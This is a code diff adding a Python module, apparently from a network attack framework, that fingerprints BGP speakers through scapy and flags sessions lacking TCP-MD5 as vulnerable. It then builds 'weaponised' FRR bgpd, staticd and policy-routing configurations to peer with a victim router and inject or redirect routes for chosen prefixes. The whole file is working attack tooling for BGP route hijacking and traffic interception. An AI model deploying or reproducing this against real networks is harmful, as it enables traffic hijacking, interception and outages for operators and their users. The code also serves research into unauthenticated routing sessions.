@@ -1,0 +1,151 @@
+from scapy.all import *
+from scapy.contrib.bgp import BGPHeader, BGPOpen, BGPCapFourBytesASN
+
+load_contrib('bgp')
+
+from netaddr import IPAddress
+from netaddr import IPNetwork
+
+import sys
+sys.path.append("..")
+
+import protocol_parser
+from state import user_var
+import utility
+
+import docker_wrapper
+
+# BGP speaks over TCP/179. AS_TRANS (23456) is used in the 2-byte my_as field
+# when the real ASN is 4 bytes and carried in a capability instead.
+AS_TRANS = 23456
+
+
+def _extract_four_byte_asn(packet):
+    """Return the 4-byte ASN from the OPEN's capabilities, if advertised."""
+    try:
+        for opt in packet[BGPOpen].opt_params:
+            cap = opt
+            while cap is not None and cap.haslayer(BGPCapFourBytesASN):
+                return cap[BGPCapFourBytesASN].asn
+    except Exception:
+        pass
+    return None
+
+
+def _has_tcp_md5(packet):
+    """True if the TCP segment carries a TCP-MD5 signature option (kind 19)."""
+    if not packet.haslayer(TCP):
+        return False
+    for opt in packet[TCP].options:
+        # scapy names the MD5 signature option 'MD5'
+        if opt[0] == 'MD5' or opt[0] == 19:
+            return True
+    return False
+
+
+def detect_if_vulnerable(packet):
+    # We fingerprint BGP speakers from their OPEN message. A session carried
+    # without a TCP-MD5 signature (and without TCP-AO) is unauthenticated and
+    # can be hijacked by a rogue speaker that the victim will peer with.
+    if not packet.haslayer(BGPOpen):
+        return False
+
+    if _has_tcp_md5(packet):
+        # Authenticated session - record it, but it is not trivially abusable.
+        return False
+
+    return True
+
+
+def get_bgp_open_data(packet):
+    open_msg = packet[BGPOpen]
+    local_as = open_msg.my_as
+    version = open_msg.version
+    hold_time = open_msg.hold_time
+    bgp_id = open_msg.bgp_id
+
+    if local_as == AS_TRANS:
+        four_byte = _extract_four_byte_asn(packet)
+        if four_byte is not None:
+            local_as = four_byte
+
+    return local_as, bgp_id, hold_time, version
+
+
+def get_packet_data(packet):
+    sourceMac, sourceIP, destinationMac, destinationIP = protocol_parser.get_data_from_layer_two_and_three(packet)
+    local_as, bgp_id, hold_time, version = get_bgp_open_data(packet)
+    md5 = _has_tcp_md5(packet)
+
+    return sourceMac, sourceIP, destinationMac, destinationIP, local_as, bgp_id, hold_time, version, md5
+
+
+def build_configurations(packet):
+    """Build the weaponised bgpd/staticd/pbrd configs.
+
+    We stand up a BGP speaker that peers with the victim and injects/redirects
+    routes. By default we use the victim's observed ASN as our own local ASN
+    (the internal-BGP case: a compromised iBGP peer or route-reflector client),
+    which is the most common unauthenticated-BGP scenario. For an eBGP target,
+    set `router bgp` to the ASN the victim expects from this peer.
+    """
+
+    our_as = packet.local_as
+    our_router_id = utility.get_ip_address_from_interface(user_var.interface)
+
+    bgpd_config = '!\n'
+    bgpd_config += 'router bgp {}\n'.format(our_as)
+    bgpd_config += ' bgp router-id {}\n'.format(our_router_id)
+    # Accept/advertise routes to eBGP peers without an explicit policy (FRR
+    # requires a route-map on eBGP sessions by default since 7.x), and allow us
+    # to advertise prefixes we do not actually have installed.
+    bgpd_config += ' no bgp ebgp-requires-policy\n'
+    bgpd_config += ' no bgp network import-check\n'
+    bgpd_config += ' neighbor {} remote-as {}\n'.format(packet.source_ip, packet.local_as)
+    bgpd_config += ' !\n'
+    bgpd_config += ' address-family ipv4 unicast\n'
+
+    staticd_config = ''
+    pbrd_config = ''
+
+    if user_var.inject or user_var.redirect:
+
+        count = 0
+
+        bgpd_config += '  redistribute static\n'
+
+        for ip in user_var.ipaddress:
+            bgpd_config += '  network {}\n'.format(ip)
+
+        for ip in user_var.redirectaddresses:
+            bgpd_config += '  network {}\n'.format(ip)
+
+        staticd_config += '!\n'
+        pbrd_config += '!\n'
+        pbrd_config += 'interface {}\n'.format(user_var.interface)
+        pbrd_config += ' pbr-policy PBRMAP\n'
+
+        for ip in user_var.ipaddress:
+            staticd_config += 'ip route {} Null0\n'.format(ip)
+
+            count += 1
+            pbrd_config += '!\n'
+            pbrd_config += 'pbr-map PBRMAP seq {}\n'.format(count)
+            pbrd_config += ' match dst-ip {}\n'.format(ip)
+            pbrd_config += ' set nexthop {}\n'.format(utility.get_default_gateway())
+
+        for ip in user_var.redirectaddresses:
+            staticd_config += 'ip route {} Null0\n'.format(ip)
+
+            count += 1
+            pbrd_config += '!\n'
+            pbrd_config += 'pbr-map PBRMAP seq {}\n'.format(count)
+            pbrd_config += ' match dst-ip {}\n'.format(ip)
+            pbrd_config += ' set nexthop {}\n'.format(utility.get_default_gateway())
+
+    bgpd_config += ' exit-address-family\n'
+    bgpd_config += '!\n'
+    staticd_config += '!\n'
+    pbrd_config += '!\n'
+
+    return bgpd_config, staticd_config, pbrd_config
